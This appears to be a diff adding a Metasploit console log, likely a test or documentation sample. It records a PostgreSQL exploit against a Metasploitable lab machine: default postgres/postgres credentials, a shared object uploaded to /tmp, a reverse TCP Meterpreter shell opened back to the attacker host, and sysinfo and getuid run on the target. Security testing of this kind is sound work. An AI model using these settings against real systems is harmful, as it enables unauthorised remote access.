@@ -1,0 +1,24 @@
+[*] Using configured payload linux/x86/meterpreter/reverse_tcp
+[*] New in Metasploit 6.4 - This module can target a SESSION or an RHOST
+RHOSTS => 192.168.100.227
+USERNAME => postgres
+PASSWORD => postgres
+PAYLOAD => linux/x86/meterpreter/reverse_tcp
+LHOST => 10.0.0.1
+LPORT => 5593
+[*] Started reverse TCP handler on 10.0.0.1:5593 
+[*] 192.168.100.227:5432 - 192.168.100.227:5432 - PostgreSQL 8.3.1 on i486-pc-linux-gnu, compiled by GCC cc (GCC) 4.2.3 (Ubuntu 4.2.3-2ubuntu4)
+[*] 192.168.100.227:5432 - Uploaded as /tmp/BWFsDpuv.so, should be cleaned up automatically
+[*] Sending stage (1062760 bytes) to 192.168.100.227
+[*] Meterpreter session 1 opened (10.0.0.1:5593 -> 192.168.100.227:39061) at 2026-03-03 15:37:57
+[*] Session 1 created in the background.
+[*] Running 'sysinfo' on meterpreter session 1 (192.168.100.227)
+Computer     : metasploitable.localdomain
+OS           : Ubuntu 8.04 (Linux 2.6.24-16-server)
+Architecture : i686
+BuildTuple   : i486-linux-musl
+Meterpreter  : x86/linux
+[*] Running 'getuid' on meterpreter session 1 (192.168.100.227)
+Server username: postgres
+[*] Killing all sessions...
+[*] 192.168.100.227 - Meterpreter session 1 closed.
